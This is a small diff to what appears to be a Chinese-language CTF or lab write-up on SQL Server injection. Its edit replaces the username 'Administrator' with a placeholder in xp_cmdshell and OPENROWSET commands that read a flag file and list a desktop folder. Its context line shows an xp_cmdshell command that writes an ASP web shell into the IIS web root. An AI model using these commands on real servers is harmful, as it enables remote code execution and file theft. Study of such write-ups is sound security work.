@@ -48,11 +48,11 @@ EXEC xp_cmdshell 'echo ^<%eval request("cmd")%^> > C:\inetpub\wwwroot\shell.asp'
 
 ```sql
 -- 读取 flag 文件常用路径
-EXEC xp_cmdshell 'type C:\Users\Administrator\Desktop\flag.txt';
-SELECT * FROM OPENROWSET(BULK 'C:\Users\Administrator\Desktop\flag.txt', SINGLE_CLOB) AS x;
+EXEC xp_cmdshell 'type C:\Users\<USER>\Desktop\flag.txt';
+SELECT * FROM OPENROWSET(BULK 'C:\Users\<USER>\Desktop\flag.txt', SINGLE_CLOB) AS x;
 
 -- 批量读取目录内容
-EXEC xp_cmdshell 'dir C:\Users\Administrator\Desktop\';
+EXEC xp_cmdshell 'dir C:\Users\<USER>\Desktop\';
 ```
 
 ## 修复建议
